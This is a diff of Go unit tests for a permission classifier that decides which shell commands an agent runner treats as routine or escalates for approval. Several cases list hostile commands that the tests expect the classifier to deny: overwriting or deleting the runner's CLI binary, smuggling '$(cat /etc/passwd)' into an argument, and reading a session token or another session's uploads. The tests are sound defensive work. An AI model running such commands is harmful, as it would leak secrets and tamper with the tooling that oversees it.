+		{name: "orbit cli register excluded", command: "'/orbit-runner-home/bin/orbit' register", want: false},
+		{name: "cp overwriting orbit cli", command: "cp evil '/orbit-runner-home/bin/orbit'", want: false},
+		{name: "rm orbit cli", command: "rm '/orbit-runner-home/bin/orbit'", want: false},
+		{name: "orbit cli reading outside /etc/passwd", command: "'/orbit-runner-home/bin/orbit' task create-batch --tasks \"$(cat /etc/passwd)\"", want: false},
+		{name: "unmatched quote", command: "echo \"unterminated", want: false},
+		{name: "unmatched paren", command: "(cd src/web && ls", want: false},
 	} {
 		t.Run(tc.name, func(t *testing.T) {
 			ask := escalation(tc.command, tc.workdir)
@@ -318,6 +883,45 @@ func TestDshAutoRoutineEscalation(t *testing.T) {
 	if dshAutoRoutineEscalation(escalation("git commit -am x", ""), "") {
 		t.Fatal("without a workspace nothing is routine")
 	}
+	t.Run("session-scoped extraRoots isolation", func(t *testing.T) {
+		uploads := "/orbit-runner-home/runs/own-session/uploads"
+		scratch := "/orbit-runner-home/runs/own-session/antigravity/antigravity-cli/brain/conv/scratch"
+		for _, tc := range []struct {
+			name    string
+			command string
+			want    bool
+		}{
+			{
+				name:    "read/write inside session uploads",
+				command: "cp out.txt " + uploads + "/report.txt && cat " + uploads + "/report.txt",
+				want:    true,
+			},
+			{
+				name:    "orbit cli reading task batch from session scratch",
+				command: `'/orbit-runner-home/bin/orbit' task create-batch --tasks "$(cat ` + scratch + `/tasks.json)" --receipt`,
+				want:    true,
+			},
+			{
+				name:    "sibling bg.token in own session dir stays carded",
+				command: "cat /orbit-runner-home/runs/own-session/bg.token",
+				want:    false,
+			},
+			{
+				name:    "other session uploads stays carded",
+				command: "cat /orbit-runner-home/runs/other-session/uploads/x",
+				want:    false,
+			},
+		} {
+			t.Run(tc.name, func(t *testing.T) {
+				if got := dshAutoRoutineEscalation(escalation(tc.command, ""), "/w", uploads, scratch); got != tc.want {
+					t.Fatalf("dshAutoRoutineEscalation(%q, extraRoots) = %v, want %v", tc.command, got, tc.want)
+				}
+			})
+		}
+		if dshAutoRoutineEscalation(escalation("cat "+scratch+"/tasks.json", ""), "/w") {
+			t.Fatal("session scratch dir must remain carded without explicit extraRoots")
+		}
+	})
 }
 
 // TestDshWritableRoots: a workspace-write session's writable set is its workspace, the platform
